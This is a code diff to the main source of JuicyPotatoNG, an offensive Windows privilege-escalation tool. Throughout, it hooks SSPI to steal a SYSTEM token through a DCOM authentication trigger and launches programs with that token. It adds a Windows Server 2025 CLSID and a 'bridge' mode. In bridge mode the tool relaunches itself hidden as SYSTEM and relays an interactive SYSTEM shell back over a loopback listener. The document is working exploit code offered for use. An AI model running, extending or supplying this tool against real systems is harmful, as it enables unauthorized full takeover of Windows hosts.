@@ -1,36 +1,80 @@
 #include "Windows.h"
 #include "stdio.h"
+#include "stdlib.h"
 #include "strsafe.h"
-#include "netfw.h"
 #include "PotatoTrigger.h"
 #include "SSPIHooks.h"
-#include "BruteforceCLSIDs.h"
+#include "Bridge.h"
 
 HANDLE g_hEventTokenStolen;
 HANDLE g_hEventAuthTriggered;
 HANDLE g_hTokenStolenPrimary;
 HANDLE g_hTokenStolenSecondary;
-BOOL g_SystemTokenStolen;
+BOOL g_systemTokenStolen;
+BOOL g_InteractiveConsole = FALSE;
 
 void usage();
 void ImpersonateInteractiveSid();
 BOOL EnablePriv(HANDLE hToken, LPCTSTR priv);
-int Juicy(wchar_t* processtype, wchar_t* appname, wchar_t* cmdline, BOOL interactiveMode);
-void SeekNonFilteredPorts();
+int Juicy(wchar_t* processtype, wchar_t* appname, wchar_t* cmdline);
+int JuicyBridge(wchar_t* processtype, wchar_t* appname, wchar_t* cmdline);
+#include <winternl.h>
+typedef NTSTATUS(WINAPI* RtlGetVersionPtr)(PRTL_OSVERSIONINFOW);
 
+BOOL IsWindows2025(void) {
+	HMODULE hNtdll = GetModuleHandleW(L"ntdll.dll");
+	RtlGetVersionPtr fn = (RtlGetVersionPtr)GetProcAddress(hNtdll, "RtlGetVersion");
+	if (!fn) return FALSE;
+
+	RTL_OSVERSIONINFOW vi = { sizeof(vi) };
+	fn(&vi);
+
+	// Windows Server 2025 / Windows 11 24H2 = 10.0.26100
+	return (vi.dwMajorVersion == 10 &&
+		vi.dwMinorVersion == 0 &&
+		vi.dwBuildNumber >= 26100);
+}
 int wmain(int argc, wchar_t** argv)
 {
-	WCHAR defaultClsidStr[] = L"{854A20FB-2D44-457D-992F-EF13785D2B51}"; // Print Notify Service CLSID
+	/* Bridge child fast path. The parent launches this same binary as
+	   "<self> --bridge <port> "<program>" "<args>"" under the stolen SYSTEM
+	   token; the child only performs the loopback relay and must run before
+	   any exploit logic. */
+	{
+		int k, bi = -1;
+		for (k = 1; k < argc; k++) {
+			if (wcscmp(argv[k], L"--bridge") == 0) { bi = k; break; }
+		}
+		if (bi >= 0) {
+			g_BridgeMode = TRUE;
+			if (bi + 1 < argc) g_BridgePort = _wtoi(argv[bi + 1]);
+			if (bi + 2 < argc) StringCchCopyW(g_BridgeProgram, 1024, argv[bi + 2]);
+			if (bi + 3 < argc) StringCchCopyW(g_BridgeArgs, 2048, argv[bi + 3]);
+			if (g_BridgePort < 1 || g_BridgePort > 65535)
+				return 1;
+			BridgeRunClient();
+			return 0;
+		}
+	}
+
+	printf("\n\n\t JuicyPotatoNG v2\n");
+	printf("\t by decoder_it & splinter_code\n\n");
+	WCHAR* defaultClsidStr;
+
+	if (IsWindows2025())
+	{
+		defaultClsidStr = (WCHAR*)L"{A9819296-E5B3-4E67-8226-5E72CE9E1FB7}";
+
+	}
+	else
+		defaultClsidStr = (WCHAR*)L"{854A20FB-2D44-457D-992F-EF13785D2B51}"; // Print Notify Service CLSID
+	//WCHAR defaultClsidStr[] = L"{854A20FB-2D44-457D-992F-EF13785D2B51}"; // Print Notify Service CLSID
 	WCHAR defaultComPort[] = L"10247";
 	PWCHAR clsidStr = defaultClsidStr;
 	PWCHAR comPort = defaultComPort;
 	PWCHAR appname = NULL;
 	PWCHAR cmdline = NULL;
 	PWCHAR processtype = NULL;
-	BOOL interactiveMode = FALSE;
-	BOOL bruteforceClsids = FALSE;
-	BOOL testingClsid = FALSE;
-	BOOL seekComPort = FALSE;
 
 	int cnt = 1;
 	while ((argc > 1) && (argv[cnt][0] == '-'))
@@ -67,27 +111,41 @@ int wmain(int argc, wchar_t** argv)
 			--argc;
 			comPort = argv[cnt];
 			break;
-		
+
 		case 'i':
-			interactiveMode = TRUE;
+			g_InteractiveConsole = TRUE;
 			break;
 
-		case 'b':
-			bruteforceClsids = TRUE;
+		case 'w':
+			g_UseBridge = TRUE;
 			break;
 
-		case 'z':
-			testingClsid = TRUE;
+		case 'P':
+			++cnt;
+			--argc;
+			g_BridgePort = _wtoi(argv[cnt]);
 			break;
 
-		case 's':
-			seekComPort = TRUE;
+		case '-':
+			if (wcscmp(argv[cnt], L"--port") == 0) {
+				++cnt;
+				--argc;
+				g_BridgePort = _wtoi(argv[cnt]);
+			}
+			else if (wcscmp(argv[cnt], L"--help") == 0) {
+				usage();
+				exit(0);
+			}
+			else {
+				printf("Wrong Argument: %S\n", argv[cnt]);
+				usage();
+				exit(-1);
+			}
 			break;
-		
+
 		case 'h':
 			usage();
 			exit(0);
-
 
 		default:
 			printf("Wrong Argument: %S\n", argv[cnt]);
@@ -98,58 +156,53 @@ int wmain(int argc, wchar_t** argv)
 		--argc;
 	}
 
-	if (!testingClsid) {
-		printf("\n\n\t JuicyPotatoNG\n");
-		printf("\t by decoder_it & splinter_code\n\n");
+	if (g_UseBridge) {
+		// Bridge mode can default both: try CreateProcessWithTokenW first
+		// (only needs SeImpersonate) and run cmd.exe when -p is omitted.
+		if (processtype == NULL) processtype = (PWCHAR)L"*";
+		if (appname == NULL) appname = (PWCHAR)L"cmd.exe";
 	}
-
-	if (bruteforceClsids) {
-		BruteforceAllClisds();
-		return 0;
-	}
-
-	if (seekComPort) {
-		SeekNonFilteredPorts();
-		return 0;
-	}
-
-	if (!testingClsid && (processtype == NULL || appname == NULL))
+	if (processtype == NULL || appname == NULL)
 	{
 		usage();
 		exit(-1);
 	}
+	// -i is documented as valid only with CreateProcessAsUser.
+	if (g_InteractiveConsole && *processtype == L't') {
+		printf("[!] -i (interactive console) is only valid with CreateProcessAsUser; ignoring.\n");
+		g_InteractiveConsole = FALSE;
+	}
+	if (g_BridgePort < 1 || g_BridgePort > 65535) {
+		printf("[-] Invalid bridge port: %d (use 1-65535).\n", g_BridgePort);
+		exit(1);
+	}
 
-	if (!testingClsid) 
-		printf("[*] Testing CLSID %S - COM server port %S \n", clsidStr, comPort);
+	printf("[*] Testing CLSID %S - COM server port %S \n", clsidStr, comPort);
 	g_hEventAuthTriggered = CreateEvent(NULL, TRUE, FALSE, NULL);
 	g_hEventTokenStolen = CreateEvent(NULL, TRUE, FALSE, NULL);
-	g_SystemTokenStolen = FALSE;
+	g_systemTokenStolen = FALSE;
 	HookSSPIForTokenStealing(clsidStr);
 	ImpersonateInteractiveSid();
 	PotatoTrigger(clsidStr, comPort, g_hEventAuthTriggered);
 	RevertToSelf();
-	
-	if (!testingClsid) {
-		if (WaitForSingleObject(g_hEventAuthTriggered, 3000) == WAIT_TIMEOUT) {
-			printf("[-] The privileged process failed to communicate with our COM Server :( Try a different COM port in the -l flag. \n");
-		}
-		else {
-			if (WaitForSingleObject(g_hEventTokenStolen, 3000) == WAIT_TIMEOUT && g_SystemTokenStolen) {
-				printf("[-] Cannot capture a valid SYSTEM token, exiting... \n");
-			}
-			else {
-				if (g_SystemTokenStolen && Juicy(processtype, appname, cmdline, interactiveMode))
-					printf("[+] Exploit successful! \n");
-				else
-					printf("[-] Exploit failed! \n");
-			}
-		}
+	if (WaitForSingleObject(g_hEventAuthTriggered, 3000) == WAIT_TIMEOUT) {
+		printf("[-] The privileged process failed to communicate with our COM Server :( Try a different COM port in the -l flag. \n");
 	}
 	else {
-		WaitForSingleObject(g_hEventAuthTriggered, 500);
-		WaitForSingleObject(g_hEventTokenStolen, 500);
+		if (WaitForSingleObject(g_hEventTokenStolen, 3000) == WAIT_TIMEOUT && g_systemTokenStolen) {
+			printf("[-] Cannot capture a valid SYSTEM token, exiting... \n");
+		}
+		else {
+			int ok = 0;
+			if (g_systemTokenStolen)
+				ok = g_UseBridge ? JuicyBridge(processtype, appname, cmdline)
+					: Juicy(processtype, appname, cmdline);
+			if (ok)
+				printf("[+] Exploit successful! \n");
+			else
+				printf("[-] Exploit failed! \n");
+		}
 	}
-	
 	CloseHandle(g_hEventAuthTriggered);
 	CloseHandle(g_hEventTokenStolen);
 	CloseHandle(g_hTokenStolenPrimary);
@@ -198,17 +251,19 @@ BOOL EnablePriv(HANDLE hToken, LPCTSTR priv)
 	return TRUE;
 }
 
-int Juicy(wchar_t* processtype, wchar_t* appname, wchar_t* cmdline, BOOL interactiveMode) {
-	wchar_t* command = NULL;
-	wchar_t desktopName[] = L"Winsta0\\default";
-	DWORD maxCmdlineLen = 30000;
-	int ret = 0;
+/* Launch a process with the stolen SYSTEM token through the selected creation
+   call. When bridgeChild is TRUE the child is spawned hidden and console-less
+   (so it can connect back over loopback); otherwise the legacy interactive
+   desktop behaviour is preserved. Returns 1 on success, 0 on failure. */
+static int LaunchTokenProcess(wchar_t* processtype, wchar_t* appname,
+	wchar_t* command, BOOL bridgeChild)
+{
 	BOOL result = FALSE, isImpersonating = FALSE;
 	PROCESS_INFORMATION pi;
 	STARTUPINFO si;
 	HANDLE hTokenCurrProc;
-	DWORD dwCreationFlags = 0;
-	DWORD sessionId = 0;
+	DWORD creationFlags = bridgeChild ? CREATE_NO_WINDOW : 0;
+	wchar_t desktopName[] = L"Winsta0\\default";
 
 	// This exploit works when you have either SeImpersonate or SeAssignPrimaryToken privileges
 	// We perform some token adjustments to succeed in both cases
@@ -216,7 +271,6 @@ int Juicy(wchar_t* processtype, wchar_t* appname, wchar_t* cmdline, BOOL interac
 	if (EnablePriv(hTokenCurrProc, SE_IMPERSONATE_NAME)) {
 		EnablePriv(g_hTokenStolenSecondary, SE_IMPERSONATE_NAME);
 		EnablePriv(g_hTokenStolenSecondary, SE_ASSIGNPRIMARYTOKEN_NAME);
-		EnablePriv(g_hTokenStolenSecondary, SE_TCB_NAME);
 		ImpersonateLoggedOnUser(g_hTokenStolenSecondary);
 		isImpersonating = TRUE;
 	}
@@ -228,103 +282,130 @@ int Juicy(wchar_t* processtype, wchar_t* appname, wchar_t* cmdline, BOOL interac
 	}
 	CloseHandle(hTokenCurrProc);
 
-	if (cmdline != NULL)
-	{
-		command = (wchar_t*)HeapAlloc(GetProcessHeap(), HEAP_ZERO_MEMORY, maxCmdlineLen * sizeof(WCHAR));
-		StringCchCopy(command, maxCmdlineLen, appname);
-		StringCchCat(command, maxCmdlineLen, L" ");
-		StringCchCat(command, maxCmdlineLen, cmdline);
-	}
-
-	if (*processtype == L'u' || *processtype == L'*')
-	{
-		ZeroMemory(&si, sizeof(STARTUPINFO));
-		ZeroMemory(&pi, sizeof(PROCESS_INFORMATION));
-		si.cb = sizeof(STARTUPINFO);
-		si.lpDesktop = desktopName;
-		dwCreationFlags = interactiveMode ? 0 : CREATE_NEW_CONSOLE;
-		if (!interactiveMode) {
-			ProcessIdToSessionId(GetCurrentProcessId(), &sessionId);
-			SetTokenInformation(g_hTokenStolenPrimary, TokenSessionId, &sessionId, sizeof(sessionId));
-		}
-		result = CreateProcessAsUserW(g_hTokenStolenPrimary, appname, command, NULL, NULL, FALSE, dwCreationFlags, NULL, L"\\", &si, &pi);
-		if (!result)
-			printf("[-] CreateProcessAsUser Failed to create proc: %d\n", GetLastError());
-		else {
-			printf("[+] CreateProcessAsUser OK\n");
-			if (interactiveMode) {
-				printf("[*] Process output:\n");
-				WaitForSingleObject(pi.hProcess, INFINITE);
-			}
-			CloseHandle(pi.hThread);
-			CloseHandle(pi.hProcess);
-			ret = 1;
-			goto cleanup;
-		}
-	}
-
 	if (*processtype == L't' || *processtype == L'*')
 	{
 		ZeroMemory(&si, sizeof(STARTUPINFO));
 		ZeroMemory(&pi, sizeof(PROCESS_INFORMATION));
 		si.cb = sizeof(STARTUPINFO);
-		si.lpDesktop = desktopName;
-		
-		result = CreateProcessWithTokenW(g_hTokenStolenPrimary, 0, appname, command, 0, NULL, NULL, &si, &pi);
+		// A bridge child must not be tied to a visible desktop.
+		if (!bridgeChild) si.lpDesktop = desktopName;
+		result = CreateProcessWithTokenW(g_hTokenStolenPrimary, 0, appname, command, creationFlags, NULL, NULL, &si, &pi);
 		if (!result)
 			printf("[-] CreateProcessWithTokenW Failed to create proc: %d\n", GetLastError());
 		else
 		{
 			printf("[+] CreateProcessWithTokenW OK\n");
-			ret = 1;
-			goto cleanup;
+			CloseHandle(pi.hThread);
+			CloseHandle(pi.hProcess);
+			if (isImpersonating) RevertToSelf();
+			return 1;
 		}
 	}
-
-cleanup:
+	if (*processtype == L'u' || *processtype == L'*')
+	{
+		ZeroMemory(&si, sizeof(STARTUPINFO));
+		ZeroMemory(&pi, sizeof(PROCESS_INFORMATION));
+		si.cb = sizeof(STARTUPINFO);
+		// -i: launch on the interactive desktop and stay attached. This is the
+		// documented "-i interactive console" behaviour and only applies to the
+		// CreateProcessAsUser path.
+		if (!bridgeChild && g_InteractiveConsole) si.lpDesktop = desktopName;
+		result = CreateProcessAsUserW(g_hTokenStolenPrimary, appname, command, NULL, NULL, FALSE, creationFlags, NULL, L"\\", &si, &pi);
+		if (!result)
+			printf("[-] CreateProcessAsUser Failed to create proc: %d\n", GetLastError());
+		else {
+			printf("[+] CreateProcessAsUser OK\n");
+			// Keep the console attached only for an interactive (-i) launch.
+			if (!bridgeChild && g_InteractiveConsole) WaitForSingleObject(pi.hProcess, INFINITE);
+			CloseHandle(pi.hThread);
+			CloseHandle(pi.hProcess);
+			if (isImpersonating) RevertToSelf();
+			return 1;
+		}
+	}
 	if (isImpersonating) RevertToSelf();
-	if (command != NULL) HeapFree(GetProcessHeap, 0, command);
-	fflush(stdout);
+	return 0;
+}
+
+int Juicy(wchar_t* processtype, wchar_t* appname, wchar_t* cmdline) {
+	wchar_t* command = NULL;
+	DWORD maxCmdlineLen = 30000;
+	int ret;
+
+	if (cmdline != NULL)
+	{
+		command = (wchar_t*)HeapAlloc(GetProcessHeap(), HEAP_ZERO_MEMORY, maxCmdlineLen * sizeof(WCHAR));
+		if (command == NULL)
+			return 0;
+		StringCchCopyW(command, maxCmdlineLen, appname);
+		StringCchCatW(command, maxCmdlineLen, L" ");
+		StringCchCatW(command, maxCmdlineLen, cmdline);
+	}
+
+	ret = LaunchTokenProcess(processtype, appname, command, FALSE);
+	if (command != NULL) HeapFree(GetProcessHeap(), 0, command);
 	return ret;
 }
 
-void SeekNonFilteredPorts() {
-	INetFwMgr* pNetFwMgr;
-	INetFwPolicy* pNetFwPolicy;
-	INetFwProfile* pNetFwProfile;
-	VARIANT allowed, restricted;
-	VARIANT_BOOL firewallEnabled;
-	printf("[*] Finding suitable port not filtered by Windows Defender Firewall to be used in our local COM Server port.\n");
-	CoInitialize(NULL);
-	CoCreateInstance(CLSID_NetFwMgr, NULL, CLSCTX_INPROC_SERVER, IID_INetFwMgr, (LPVOID*)&pNetFwMgr);
-	pNetFwMgr->get_LocalPolicy(&pNetFwPolicy);
-	pNetFwPolicy->get_CurrentProfile(&pNetFwProfile);
-	pNetFwProfile->get_FirewallEnabled(&firewallEnabled);
-	if (!firewallEnabled) {
-		printf("[*] Windows Defender Firewall not enabled. Every COM port will work.\n");
-	}
-	else {
-		for (LONG portNumber = 20; portNumber < 65535; portNumber++) {
-			pNetFwMgr->IsPortAllowed((BSTR)L"System", NET_FW_IP_VERSION_ANY, portNumber, (BSTR)L"", NET_FW_IP_PROTOCOL_TCP, &allowed, &restricted);
-			if (allowed.boolVal) {
-				printf("[+] Found non filtered port: %d \n", portNumber);
-			}
-		}
-	}
-	pNetFwProfile->Release();
-	pNetFwPolicy->Release();
-	pNetFwMgr->Release();
-	pNetFwMgr->Release();
-	CoUninitialize();
-}
+/* Bridge mode: arm a 127.0.0.1 listener, then launch "<self> --bridge ..." with
+   the stolen SYSTEM token. The child connects back and relays the chosen
+   program into this console, giving an interactive SYSTEM shell without a
+   usable desktop and without needing SeAssignPrimaryToken. */
+int JuicyBridge(wchar_t* processtype, wchar_t* appname, wchar_t* cmdline) {
+	wchar_t self[MAX_PATH];
+	wchar_t* childArgs = NULL;
+	wchar_t* childCmd = NULL;
+	const DWORD maxArgs = 8192;
+	const DWORD maxCmd = MAX_PATH + 8192 + 8;
+	const wchar_t* prog = (appname && appname[0]) ? appname : L"cmd.exe";
+	int ret = 0;
 
+	if (GetModuleFileNameW(NULL, self, MAX_PATH) == 0) {
+		printf("[-] GetModuleFileName failed (%lu).\n", GetLastError());
+		return 0;
+	}
+
+	childArgs = (wchar_t*)HeapAlloc(GetProcessHeap(), HEAP_ZERO_MEMORY, maxArgs * sizeof(WCHAR));
+	childCmd = (wchar_t*)HeapAlloc(GetProcessHeap(), HEAP_ZERO_MEMORY, maxCmd * sizeof(WCHAR));
+	if (childArgs == NULL || childCmd == NULL) {
+		printf("[-] Out of memory building the bridge command line.\n");
+		goto cleanup;
+	}
+
+	// Arguments forwarded to the child: --bridge <port> "<program>" "<args>"
+	StringCchPrintfW(childArgs, maxArgs, L"--bridge %d \"%ls\" \"%ls\"",
+		g_BridgePort, prog, (cmdline && cmdline[0]) ? cmdline : L"");
+	// Full command line used to launch the child (self is quoted for spaces).
+	StringCchPrintfW(childCmd, maxCmd, L"\"%ls\" %ls", self, childArgs);
+
+	if (!BridgeStartListener(g_BridgePort)) {
+		printf("[-] Could not start the loopback listener on 127.0.0.1:%d.\n", g_BridgePort);
+		goto cleanup;
+	}
+
+	printf("[*] Launching bridge payload as SYSTEM (program: %ls) ...\n", prog);
+	if (!LaunchTokenProcess(processtype, self, childCmd, TRUE)) {
+		printf("[-] Could not launch the bridge payload.\n");
+		BridgeStopListener();
+		goto cleanup;
+	}
+
+	printf("[*] Waiting for the SYSTEM shell on 127.0.0.1:%d ...\n", g_BridgePort);
+	printf("    Type commands here; type 'exit' inside the shell to end.\n");
+	fflush(stdout);
+	BridgeWaitForShell();
+	ret = 1;
+
+cleanup:
+	if (childArgs != NULL) HeapFree(GetProcessHeap(), 0, childArgs);
+	if (childCmd != NULL) HeapFree(GetProcessHeap(), 0, childCmd);
+	return ret;
+}
 
 void usage()
 {
-	printf("\n\n\t JuicyPotatoNG\n");
-	printf("\t by decoder_it & splinter_code\n\n");
-
 	printf("\n");
+
 	printf("Mandatory args: \n"
 		"-t createprocess call: <t> CreateProcessWithTokenW, <u> CreateProcessAsUser, <*> try both\n"
 		"-p <program>: program to launch\n"
@@ -334,14 +415,17 @@ void usage()
 	printf("Optional args: \n"
 		"-l <port>: COM server listen port (Default 10247)\n"
 		"-a <argument>: command line argument to pass to program (default NULL)\n"
-		"-c <CLSID>: (Default {854A20FB-2D44-457D-992F-EF13785D2B51})\n"
-		"-i : Interactive Console (valid only with CreateProcessAsUser)\n"
+		"-c <CLSID> (Default {854A20FB-2D44-457D-992F-EF13785D2B51})\n"
+		"-i : interactive console (valid only with CreateProcessAsUser, i.e. -t u)\n"
 	);
 
 	printf("\n\n");
-	printf("Additional modes: \n"
-		"-b : Bruteforce all CLSIDs. !ALERT: USE ONLY FOR TESTING. About 1000 processes will be spawned!\n"
-		"-s : Seek for a suitable COM port not filtered by Windows Defender Firewall\n"
+	printf("Bridge mode (interactive SYSTEM shell over loopback): \n"
+		"-w : enable the loopback bridge (default cmd.exe; -p overrides)\n"
+		"-P <port>, --port <port> : bridge listener port (Default 4444)\n"
+		"    With -w, -t defaults to * (CreateProcessWithTokenW first) and\n"
+		"    -p defaults to cmd.exe. Loopback only (127.0.0.1).\n"
+		"    --bridge is internal and used by the child; do not pass it manually.\n"
 	);
 
 }
